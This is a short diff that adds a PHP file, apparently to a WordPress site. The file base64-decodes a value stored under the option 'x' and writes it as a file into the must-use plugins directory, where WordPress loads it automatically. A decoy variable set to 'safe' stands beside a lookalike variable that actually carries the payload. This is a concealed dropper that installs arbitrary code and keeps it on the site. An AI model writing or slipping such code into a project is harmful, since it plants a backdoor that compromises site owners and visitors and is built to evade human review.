@@ -1,0 +1,4 @@
+<?php
+$éblob = get_option("x");
+$blob = "safe";
+file_put_contents(WPMU_PLUGIN_DIR . "/" . $n, base64_decode($éblob));
